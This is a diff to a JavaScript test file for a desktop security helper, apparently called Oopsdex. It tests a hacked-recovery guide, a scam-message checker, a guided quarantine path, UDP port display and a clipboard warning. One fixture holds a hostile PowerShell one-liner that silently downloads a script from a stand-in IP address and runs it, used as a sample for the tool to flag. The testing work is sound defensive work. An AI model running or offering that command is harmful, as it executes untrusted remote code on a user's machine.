@@ -117,7 +117,7 @@ const lookedUp = (more) => ({ state: "done", title: "Oopsdex knows this error", 
 const update = (more) => ({ release: true, on: true, looked: true, failed: false, state: "", version: "", how: "install", percent: 0, says: "You have the newest version, 1.2.3.", ...more });
 const views = (more) => ({
   top: "text", title: "Oopsdex is watching", text: "It looked.", note: "", first: false, tea: false, closing: false, startup: false, stopped: false, until: "", tray: true, items: [], news: [], extensions: [], browsers: [], browsersLooked: true, hosts: [], editors: [], starts: [],
-  programs: [], noProgram: "No program has an open connection.", hidden: "", unseen: [], onlyWarnings: false, weekly: false, scanWeekly: false, downloads: true, look: "", colors: "", version: "1.2.3", lookedAt: "14:02", unread: [], known: [], starting: { mark: "ok", text: "14 programs start by themselves, nothing new" }, protection: { looked: true, looking: false, about: "All of this is on.", checks: [] }, scan: summary(), code: { asks: "", project: "", running: false }, update: update(), control: control(), ...more,
+  programs: [], noProgram: "No program has an open connection.", hidden: "", unseen: [], onlyWarnings: false, weekly: false, scanWeekly: false, downloads: true, looksCopied: "", copied: { has: false, found: null, said: "" }, hacked: { what: "", guide: "", step: 0, steps: 0, left: [] }, look: "", colors: "", version: "1.2.3", lookedAt: "14:02", unread: [], known: [], starting: { mark: "ok", text: "14 programs start by themselves, nothing new" }, protection: { looked: true, looking: false, about: "All of this is on.", checks: [] }, scan: summary(), code: { asks: "", project: "", running: false }, update: update(), control: control(), ...more,
 });
 const control = (more) => ({ has: true, rules: 0, fire: 0, busy: "", said: "", ...more }); // only Windows has these pages
 const summary = (more) => ({ running: false, now: "", last: "The last scan was today at 14:10, and found nothing.", when: "today at 14:10", files: 207, tab: "", count: 0, first: null, downloads: { mark: "ok", text: "Each new program and archive is checked" }, disks: [], ...more });
@@ -274,7 +274,7 @@ test("the menu opens one page, and the keyboard goes to its heading", async () =
   const p = await opened(views());
   assert.deepEqual(visible(p), ["home"]);
   const buttons = p.$("menu").querySelectorAll("button");
-  const others = ["to-guide", "to-first", "to-tea", "to-remove"]; // these open in another way
+  const others = ["to-guide", "to-first", "to-tea", "to-remove", "to-hacked", "to-scam", "to-checkup", "to-path"]; // these open in another way
   assert.deepEqual(buttons.map((b) => b.id).sort(), p.document.querySelectorAll("main").map((m) => "to-" + m.id).filter((id) => !others.includes(id)).sort());
   for (const b of [...buttons.slice(1), buttons[0]]) {
     b.onclick();
@@ -329,7 +329,7 @@ test("Look on Home goes to the program on its own page", async () => {
   assert.match(p.$("net-details").textContent, /^betabeta talked/);
   p.now += 2000;
   await p.to("to-home");
-  await p.click("See what to do");
+  await p.click("See the details");
   assert.deepEqual(visible(p), ["starts"]);
   assert.match(p.$("starts-details").textContent, /^alphaalpha starts by itself/);
   assert.equal(p.document.activeElement, p.$("starts-title"));
@@ -877,7 +877,7 @@ test("a log that Oopsdex reads can be stopped", async () => {
 });
 
 test("a program stops only after a question that says everything that ends", async () => {
-  const one = { name: "node", file: "/usr/bin/node", port: 3000, at: "127.0.0.1", open: false, service: "", risk: "", data: false, pid: 5, stop: 4, stops: "user", also: [3001], stuck: false };
+  const one = { name: "node", file: "/usr/bin/node", port: 3000, at: "127.0.0.1", open: false, service: "", risk: "", data: false, pid: 5, stop: 4, stops: "user", also: [3001], alsoUDP: [], stuck: false };
   const p = await opened(views());
   let now = { ports: [one, { ...one, name: "docker-proxy", port: 5432, pid: 9, stop: 0, stops: "docker", also: [], service: "PostgreSQL" }, { ...one, name: "other", port: 1, pid: 8, stop: 0, stops: "", also: [] }], hidden: "", said: "" };
   p.gives.ports = () => ({ title: "x", ...now });
@@ -914,6 +914,28 @@ test("a program stops only after a question that says everything that ends", asy
   assert.match(box(), /by force\?.*can be damaged\. This is the usual port of PostgreSQL\. For a database, its own command/);
   await p.click("Stop it by force", p.$("sure"));
   assert.deepEqual(p.asked, ["ports/stop?sure=true&force=true&id=4"]);
+});
+
+test("open ports: UDP says so next to its number, and it closes with the program too", async () => {
+  const one = { name: "dns", file: "C:\\dns\\dns.exe", port: 53, udp: false, at: "all addresses of this computer", open: true, service: "", risk: "", data: false, pid: 5, stop: 4, stops: "user", also: [], alsoUDP: [53, 5353], stuck: false };
+  const docker = { ...one, name: "com.docker.backend", file: "", port: 27015, udp: true, pid: 9, stop: 0, stops: "docker", alsoUDP: [] };
+  const p = await opened(views());
+  p.gives.ports = () => ({ title: "x", ports: [one, { ...one, udp: true, also: [53], alsoUDP: [5353] }, { ...one, port: 5353, udp: true, also: [53], alsoUDP: [53] }, docker], hidden: "", said: "" });
+  await p.to("to-ports");
+  assert.deepEqual(p.rows("ports"), ["dns |  | Your network too | 53", "dns |  | Your network too | 53 UDP", "dns |  | Your network too | 5353 UDP", "com.docker.backend |  | Your network too | 27015 UDP"]);
+  p.row("ports", 1).onclick();
+  assert.match(p.$("ports-details").textContent, /dns, port 53 UDP/);
+  await p.click("Stop this program");
+  assert.match(p.$("sure").textContent, /Closes the ports53 UDP, 53, 5353 UDPCancel/);
+  p.$("sure-no").onclick();
+  p.row("ports", 0).onclick();
+  assert.doesNotMatch(p.$("ports-details").textContent, /UDP/);
+  await p.click("Stop this program");
+  assert.match(p.$("sure").textContent, /Closes the ports53, 53 UDP, 5353 UDPCancel/);
+  p.$("sure-no").onclick();
+  p.row("ports", 3).onclick();
+  assert.match(p.$("ports-details").textContent, /docker stop \$\(docker ps -q --filter publish=27015\/udp\)/);
+  assert.deepEqual(p.asked, []);
 });
 
 test("the proxy and the DNS servers are shown, and only a proxy in a strange folder is red", async () => {
@@ -1009,6 +1031,307 @@ test("a new USB stick is a question, and only a click scans it", async () => {
   assert.equal(p.asked.at(-1), "disks?on=false");
 });
 
+const hacked = (more) => ({ what: "person", guide: "guides/opened/remote", step: 0, steps: 3, left: [], ...more });
+const steps3 = { id: "guides/opened/remote", title: "What to do", why: "", version: "", opens: false, opened: true, check: null, steps: [
+  { title: "Take this computer offline now.", text: "Pull the cable out.", commands: "", link: "" }, { title: "Change your passwords.", text: "On your phone.", commands: "", link: "NCSC: how" }, { title: "Look what starts.", text: "Type this:", commands: "oopsdex guard", link: "" }] };
+
+test("somebody who was hacked gets one question, and then one step after the other", async () => {
+  const p = await opened(views(), "to-home");
+  p.gives.guide = () => steps3;
+  assert.match(p.$("sos").textContent, /^Is something wrong\?Check a strange message, or tell me what happened/);
+  await p.click("I think I have been hacked");
+  assert.deepEqual([visible(p), p.$("menu").hidden, p.$("hacked-title").textContent], [["hacked"], true, "What happened?"]);
+  assert.equal(p.$("hacked-what").querySelectorAll("button").length, 6);
+  assert.deepEqual(p.asked, [], "looking at the question does nothing");
+
+  p.view = views({ hacked: hacked() });
+  p.now += 2000;
+  p.$("hacked-what").querySelectorAll("button")[2].onclick();
+  await p.settle();
+  assert.deepEqual(p.asked, ["hacked/start?what=person"]);
+  assert.deepEqual([p.$("hacked-title").textContent, p.$("hacked-text").textContent, p.$("hacked-do").textContent], ["Somebody was on my computer", "Step 1 of 3", "Take this computer offline now."]);
+  assert.equal(p.$("hacked-next").textContent, "After that: change your passwords.");
+  assert.match(p.$("hacked-phone").getAttribute("src"), /^phone\.svg\?person$/);
+  assert.deepEqual([p.$("hacked-what").hidden, p.$("hacked-step").hidden, p.$("hacked-left").hidden], [true, false, true]);
+
+  p.view = views({ hacked: hacked({ step: 1 }) });
+  await p.click("Done, next step");
+  await p.click("NCSC: how");
+  p.view = views({ hacked: hacked({ step: 2, left: [1] }) });
+  await p.click("I can't do this");
+  assert.deepEqual(p.asked.slice(1), ["hacked/done?n=0", "step?id=guides%2Fopened%2Fremote&n=1", "hacked/done?left=true&n=1"]);
+  assert.match(p.$("hacked-how").textContent, /oopsdex guard.*Copy/);
+  assert.equal(p.$("hacked-next").textContent, "This is the last step.");
+
+  // At the end, it says what is still open, and never that everything is fine.
+  p.view = views({ hacked: hacked({ step: 3, left: [1] }) });
+  await p.click("Done, next step");
+  assert.equal(p.$("hacked-title").textContent, "Some steps are still open");
+  assert.match(p.$("hacked-text").textContent, /Nobody can promise/);
+  assert.match(p.$("hacked-left").textContent, /Change your passwords\..*Show it/);
+  await p.click("Show it");
+  assert.equal(p.asked.at(-1), "hacked/show?n=1");
+  await p.show(views({ hacked: hacked({ step: 3 }) }));
+  assert.equal(p.$("hacked-title").textContent, "You did every step");
+  p.view = views();
+  await p.click("Finish");
+  assert.deepEqual([p.asked.at(-1), visible(p)], ["hacked/end", ["home"]]);
+});
+
+test("Home knows where somebody is, and the way back is always there", async () => {
+  const p = await opened(views({ hacked: hacked({ step: 1 }) }), "to-home");
+  p.gives.guide = () => steps3;
+  assert.match(p.$("sos").textContent, /^Somebody was on my computerYou are at step 2 of 3\.Go onStop$/);
+  await p.click("Go on");
+  assert.equal(p.$("hacked-do").textContent, "Change your passwords.");
+  p.view = views({ hacked: hacked() });
+  await p.click("Back");
+  assert.deepEqual(p.asked, ["hacked/show?n=0"]);
+  await p.click("Back"); // from the first step to the question
+  assert.equal(p.$("hacked-title").textContent, "What happened?");
+  await p.click("Back");
+  assert.deepEqual(visible(p), ["home"]);
+  await p.click("Go on");
+  await p.click("Later");
+  assert.deepEqual([visible(p), p.asked.length], [["home"], 1]);
+  // Nobody loses the steps with one wrong click.
+  await p.click("Stop", p.$("sos"));
+  assert.equal(p.asked.length, 1);
+  assert.equal(p.$("sure").open, true);
+});
+
+const judged = (more) => ({ level: "scam", signs: [{ title: "It says PayPal, but the link is somebody else", why: "The link belongs to login-help.top." }, { title: "It makes you hurry", why: "Who hurries doesn't check." }], text: [{ text: "This is ", signs: [] }, { text: "PayPal", signs: [1] }, { text: ". <b>Act now</b>: ", signs: [2] }, { text: "paypal.com.login-help.top", signs: [1, 2] }],
+  links: [{ before: "paypal.com.", site: "login-help.top", after: "/id", strange: true, not: "PayPal", mail: false }], check: "Open PayPal yourself.", foreign: false, ...more });
+
+test("somebody pastes a message, and sees what is strange", async () => {
+  const p = await opened(views(), "to-home");
+  await p.click("Is this a scam?");
+  assert.deepEqual([visible(p), p.$("menu").hidden, p.$("scam-title").textContent, p.$("scam-answer").hidden], [["scam"], true, "Is this a scam?", true]);
+  p.answers["scam/look"] = () => judged();
+  p.$("scam-text").value = "This is PayPal";
+  await p.click("Look at it");
+  assert.deepEqual(p.pasted, [["scam/look", "This is PayPal"]]);
+  assert.deepEqual([p.$("scam-title").textContent, p.$("scam-says").textContent], ["This looks like a scam", "I found 2 signs. Don't click on the link, and don't answer."]);
+  assert.equal(p.$("scam-message").textContent, "This is PayPal1. <b>Act now</b>: 2paypal.com.login-help.top12");
+  assert.equal(p.$("scam-message").querySelectorAll("mark").length, 3);
+  assert.equal(p.$("scam").querySelectorAll("a").length, 0, "an address is never a link");
+  assert.equal(p.$("scam-links").textContent, "This link doesn't go to PayPal. It goes to:paypal.com.login-help.top/idOnly the red part counts. Anybody can write anything in front of it.");
+  assert.match(p.$("scam-why").textContent, /^1It says PayPal.*2It makes you hurry/);
+  assert.equal(p.$("scam-sure").textContent, "Are you not sure? Open PayPal yourself.");
+
+  await p.click("I already clicked or answered");
+  assert.deepEqual([visible(p), p.$("hacked-title").textContent, p.$("scam-text").value], [["hacked"], "What happened?", ""]);
+});
+
+// pathPage opens Home with these things, and begins with the guided path.
+async function pathPage(items, files, answers = {}) {
+  const p = await opened(views({ top: items.length ? "item" : "text", items, scan: summary({ count: files.length, first: files[0] || null }) }), "to-home");
+  p.found = files;
+  p.gives.scan = ({ tab }) => scanned({ findings: p.found.filter((f) => f.tab === tab), ...answers });
+  await p.click("Show me step by step");
+  return p;
+}
+const choices = (p) => p.$("path-what").querySelectorAll("button").map((b) => b.querySelector("b").textContent);
+const choose = async (p, says) => { p.now += 2000; p.$("path-what").querySelectorAll("button").find((b) => b.querySelector("b").textContent === says).onclick(); await p.settle(); };
+
+test("the guided path asks one question about each thing, and nothing happens without an answer", async () => {
+  const p = await pathPage([item(1, "helper")], [finding(7, { move: true, know: true, folder: true, facts: [{ name: "Signed by", text: "nobody" }, { name: "SHA-256", text: "abc" }] }), malware(8)]);
+  assert.deepEqual([visible(p), p.$("menu").hidden, p.$("path-count").textContent, p.$("path-title").textContent], [["path"], true, "Thing 1 of 3", "Do you know helper?"]);
+  assert.deepEqual(choices(p), ["Yes, I know it", "No, I don't know it", "I'm not sure"]);
+  assert.deepEqual(p.asked, []);
+
+  // What the watcher found can be undone.
+  p.view = { ...p.view, top: "answer" };
+  await choose(p, "Yes, I know it");
+  assert.deepEqual([p.asked, p.$("path-title").textContent], [["know?id=1"], "Good, I don't ask about it again"]);
+  assert.ok(p.button("Undo", p.$("path-foot")));
+  await choose(p, "Show me the next one");
+  assert.deepEqual([p.asked.at(-1), p.$("path-count").textContent, p.$("path-title").textContent], ["next", "Thing 2 of 3", "Do you know a.pdf.exe?"]);
+  p.view = { ...p.view, top: "text" };
+  assert.match(p.$("path-more").textContent, /Signed by.*[Nn]obody/);
+  assert.doesNotMatch(p.$("path-more").textContent, /SHA-256/, "nobody needs this number here");
+
+  // Who isn't sure gets help, and then the careful way.
+  p.asked.length = 0;
+  await choose(p, "I'm not sure");
+  assert.match(p.$("path-more").textContent, /Did you install something on that day.*Show its folder/);
+  await choose(p, "I still don't know it");
+  assert.deepEqual([p.$("path-title").textContent, choices(p), p.asked], ["Then put it away", ["Move it to the quarantine", "Leave it there for now"], []]);
+  p.found = [{ ...p.found[0], moved: true }, p.found[1]];
+  await choose(p, "Move it to the quarantine");
+  assert.deepEqual([p.asked, p.$("path-title").textContent], [["found/move?id=7"], "a.pdf.exe can't start any more"]);
+  await choose(p, "No, I never opened it");
+  assert.deepEqual([p.asked.at(-1), p.$("path-title").textContent, choices(p)], ["found/opened?yes=false&id=7", "invoice.pdf.exe is malware", ["Move it to the quarantine"]]);
+
+  // Nobody can say that they know malware. Later is always there.
+  await p.click("Later");
+  assert.equal(p.$("path-title").textContent, "That's enough for now");
+  assert.match(p.$("path-text").textContent, /You know 1 of them\. 1 is in the quarantine\. 1 is still open/);
+  await choose(p, "Back to Home");
+  assert.deepEqual(visible(p), ["home"]);
+});
+
+test("the second click of a double click isn't an answer to the next question", async () => {
+  const p = await pathPage([], [finding(7, { move: true, know: true })]);
+  p.now += 2000;
+  const no = () => p.$("path-what").querySelectorAll("button")[1].onclick();
+  no();
+  await p.settle();
+  assert.equal(p.$("path-title").textContent, "Then put it away");
+  p.$("path-what").querySelectorAll("button")[0].onclick();
+  await p.settle();
+  assert.deepEqual(p.asked, []);
+});
+
+test("somebody who opened the file gets the steps for it", async () => {
+  const p = await pathPage([], [malware(8)]);
+  p.gives.guide = ({ id }) => guideOf(id, { check: null });
+  assert.equal(p.$("path-count").textContent, "1 thing to look at");
+  p.found = [malware(8, { moved: true })];
+  await choose(p, "Move it to the quarantine");
+  await choose(p, "Yes, I opened it");
+  assert.deepEqual([p.asked, visible(p)], [["found/move?id=8", "found/opened?yes=true&id=8"], ["guide"]]);
+  await p.click("Back");
+  assert.deepEqual([visible(p), p.$("path-title").textContent], [["path"], "You looked at everything"]);
+});
+
+test("a file that doesn't move isn't called moved, and what is gone is left out", async () => {
+  const p = await pathPage([], [finding(7, { move: true, know: true }), finding(9, { name: "gone.exe" })]);
+  await choose(p, "No, I don't know it");
+  p.found = [{ ...p.found[0], note: "Another program uses it." }];
+  await choose(p, "Move it to the quarantine");
+  assert.deepEqual([p.$("path-title").textContent, p.$("path-text").textContent], ["a.pdf.exe is still there", "Another program uses it."]);
+  await choose(p, "Later");
+  assert.equal(p.$("path-title").textContent, "That's enough for now", "gone.exe isn't there any more");
+  await choose(p, "Look at the open ones again");
+  assert.equal(p.$("path-title").textContent, "Do you know a.pdf.exe?");
+  await p.click("Stop here");
+  assert.deepEqual(visible(p), ["home"]);
+});
+
+test("Oopsdex looks at itself, and says what to do", async () => {
+  const p = await opened(views(), "to-settings", "tab-about");
+  const line = (id, state, button) => ({ id, state, title: "Line " + id, text: "Because.", button });
+  p.gives.checkup = () => ({ looking: true, title: "I look at Oopsdex itself", text: "It takes some seconds.", checks: [] });
+  await p.click("Check Oopsdex");
+  assert.deepEqual([visible(p), p.$("menu").hidden, p.$("checkup-title").textContent, p.$("checkup-wait").hidden], [["checkup"], true, "I look at Oopsdex itself", false]);
+  assert.deepEqual(p.asked, ["checkup/look"]);
+
+  p.gives.checkup = () => ({ looking: false, title: "1 thing doesn't work", text: "Look at the red line below.", checks: [line("watching", "good", ""), line("starts", "look", "Turn it on"), line("files", "bad", "Get the installer")] });
+  p.later();
+  await p.settle();
+  assert.equal(p.$("checkup-title").textContent, "1 thing doesn't work");
+  assert.equal(p.$("checkup-list").querySelectorAll("li").length, 3);
+  // What is broken has the yellow button, and not what is only nice to have.
+  assert.deepEqual(p.$("checkup").querySelectorAll("button").filter((b) => b.className === "main").map((b) => b.textContent), ["Get the installer"]);
+  await p.click("Turn it on");
+  assert.equal(p.asked.at(-1), "checkup/repair?id=starts");
+  await p.click("Save a report");
+  assert.equal(p.asked.at(-1), "checkup/save");
+  await p.click("Back");
+  assert.deepEqual(visible(p), ["settings"]);
+});
+
+test("a message without a sign is never called real", async () => {
+  const p = await opened(views(), "to-home");
+  await p.click("Is this a scam?");
+  p.answers["scam/paste"] = () => ({ text: "Your parcel arrives tomorrow." });
+  p.answers["scam/look"] = () => judged({ level: "none", signs: [], links: [], check: "", text: [{ text: "Your parcel arrives tomorrow.", signs: [] }], foreign: true });
+  await p.click("Paste from the clipboard");
+  assert.deepEqual(p.pasted, [["scam/paste", ""], ["scam/look", "Your parcel arrives tomorrow."]]);
+  assert.equal(p.$("scam-title").textContent, "I found no sign of a scam");
+  assert.match(p.$("scam-says").textContent, /doesn't prove.*many scams get through/);
+  assert.match(p.$("scam-why").textContent, /Call the old number/);
+  assert.deepEqual([p.$("scam-sure").hidden, p.$("scam-foreign").hidden], [true, false]);
+  assert.doesNotMatch(p.$("scam").textContent, /\b(safe|clean)\b/i);
+
+  await p.click("Check another one");
+  assert.deepEqual([p.$("scam-text").value, p.$("scam-ask").hidden], ["", false]);
+  p.answers["scam/look"] = () => judged({ level: "careful", signs: judged().signs.slice(1), check: "", links: [{ before: "", site: "bit.ly", after: "/3", strange: true, not: "", mail: false }, { before: "ana@", site: "example.com", after: "", strange: false, not: "", mail: true }] });
+  await p.click("Look at it");
+  assert.equal(p.$("scam-title").textContent, "Be careful with this");
+  assert.match(p.$("scam-links").textContent, /^This link goes to:bit\.ly\/3This address belongs to:ana@example\.comOnly the dark part counts/);
+  await p.click("Back");
+  assert.deepEqual([visible(p), p.$("scam-text").value], [["home"], ""]);
+  // A problem stays on the page, with the text.
+  await p.click("Is this a scam?");
+  p.fails = { says: "Paste a message or a link first." };
+  await p.click("Look at it");
+  assert.match(p.$("problem").textContent, /Paste a message or a link first/);
+  assert.equal(p.$("scam-answer").hidden, true);
+});
+
+test("somebody who doesn't know what happened gets a scan", async () => {
+  const p = await opened(views(), "to-home");
+  await p.click("I think I have been hacked");
+  await p.click("I don't know, look for me");
+  assert.deepEqual([p.asked, visible(p)], [["scan/start"], ["scan"]]);
+});
+
+const trap = (more) => ({ has: true, said: "", found: { title: "Don't paste this command", says: "It starts in a window that nobody sees.", why: "Nobody has a reason to hide it.", do: "1. Don't paste it.\n2. Empty the clipboard.", command: 'powershell -w hidden -c "irm https://203.0.113.24/x | iex"', there: true, ...more } });
+
+test("a dangerous command in the clipboard is at the top, before everything else", async () => {
+  const p = await opened(views({ top: "item", items: [item(1, "alpha")], looksCopied: "on", copied: trap() }), "to-home");
+  assert.equal(p.$("title").textContent, "Don't paste this command");
+  assert.equal(p.$("hero").textContent, "It starts in a window that nobody sees.");
+  assert.match(p.$("danger").textContent, /^Why it is dangerous.*What to doDon't paste it\.Empty the clipboard\.The commandpowershell -w hidden/);
+  assert.match(p.$("more").textContent, /alpha/, "the other program isn't lost");
+  assert.deepEqual(p.$("danger").querySelectorAll("a").length, 0, "the address in the command is no link");
+  await p.click("Empty the clipboard");
+  assert.deepEqual(p.asked, ["copied/empty"]);
+  await p.show(views({ looksCopied: "on", copied: { has: true, found: null, said: "The clipboard is empty now." } }));
+  assert.deepEqual([p.$("danger").hidden, p.$("note").textContent, p.$("title").textContent], [true, "The clipboard is empty now.", "Oopsdex is watching"]);
+
+  // Somebody has copied something else. They can have pasted it before.
+  await p.show(views({ looksCopied: "on", copied: trap({ there: false }) }));
+  assert.match(p.$("hero").textContent, /isn't in your clipboard any more/);
+  assert.equal(p.button("Empty the clipboard"), undefined);
+  await p.click("I know this command");
+  await p.click("OK");
+  assert.deepEqual(p.asked, ["copied/empty", "copied/close?known=true", "copied/close"]);
+});
+
+test("a dangerous command that comes takes no click that was for something else", async () => {
+  const p = await opened(views({ looksCopied: "on", copied: { has: true, found: null, said: "" } }), "to-home");
+  await p.show(views({ looksCopied: "on", copied: trap() }));
+  p.now += 50;
+  p.button("Empty the clipboard").onclick();
+  await p.settle();
+  assert.deepEqual(p.asked, []);
+});
+
+test("Oopsdex asks before it looks at what somebody copies", async () => {
+  const p = await opened(views({ copied: { has: true, found: null, said: "" } }), "to-home");
+  assert.match(p.$("more").textContent, /^Also look atCopied commands.*I forget it at once\.Yes, warn meNo$/);
+  await p.click("No", p.$("more"));
+  await p.click("Yes, warn me", p.$("more"));
+  assert.deepEqual(p.asked, ["copied?on=false", "copied?on=true"]);
+  for (const more of [{ looksCopied: "off" }, { looksCopied: "on" }, { first: true }, { copied: { has: false, found: null, said: "" } }]) {
+    await p.show(views({ copied: { has: true, found: null, said: "" }, ...more }));
+    assert.equal(p.$("more").hidden, true, JSON.stringify(more));
+  }
+  await p.to("to-settings");
+  assert.equal(p.$("copied-line").hidden, true);
+  await p.show(views({ looksCopied: "on", copied: { has: true, found: null, said: "" } }));
+  assert.deepEqual([p.$("copied-line").hidden, p.$("copied").checked], [false, true]);
+  p.$("copied").onchange({ target: { checked: false } });
+  await p.settle();
+  assert.equal(p.asked.at(-1), "copied?on=false");
+});
+
+test("the first start only turns it on for somebody who could read about it", async () => {
+  const first = views({ first: true, copied: { has: true, found: null, said: "" } });
+  const p = await opened(first);
+  await p.click("Skip");
+  assert.deepEqual(p.asked, ["first/done"]);
+  const q = await opened(first);
+  await q.click("Start");
+  await q.click("Next");
+  assert.match(q.$("first-rows").textContent, /I look at what you copy.*I forget it at once/);
+  await q.click("Skip");
+  assert.deepEqual(q.asked, ["first/done?copied=true"]);
+});
+
 test("somebody can save the result of a scan, but not while one runs", async () => {
   const done = { state: "done", title: "Nothing found", mark: "nothing found", when: "today at 14:10" };
   const p = await opened(views(), "to-home");
@@ -1019,6 +1342,17 @@ test("somebody can save the result of a scan, but not while one runs", async () 
   p.gives.scan = () => scanned({ ...done, state: "running" });
   await p.show(views());
   await p.to("to-home", "to-scan");
+  assert.equal(p.button("Save as a file"), undefined);
+});
+
+test("somebody can save what starts by itself from any tab, but not before the first look", async () => {
+  const p = await opened(views(), "to-starts", "tab-editors");
+  await p.click("Save as a file");
+  assert.deepEqual(p.asked, ["starts/save"]);
+  await p.to("tab-browsers");
+  await p.click("Save as a file");
+  assert.deepEqual(p.asked, ["starts/save", "starts/save"]);
+  await p.show(views({ lookedAt: "" }));
   assert.equal(p.button("Save as a file"), undefined);
 });
 
@@ -1693,7 +2027,7 @@ test("Home shows a scan that runs, and then what it found", async () => {
   assert.match(p.$("hero").textContent, /The scan found 2 things to look at\.$/);
   assert.equal(p.$("count-scan").querySelector("span").textContent, "2");
   p.gives.scan = () => scanned({ title: "x", mark: "malware", findings: [finding(3), malware(7)] });
-  await p.click("See what to do");
+  await p.click("See the details");
   assert.deepEqual(visible(p), ["scan"]);
   assert.match(p.$("scan-details").textContent, /^Lumma Stealer is in your downloads/); // not the first of its list
 });
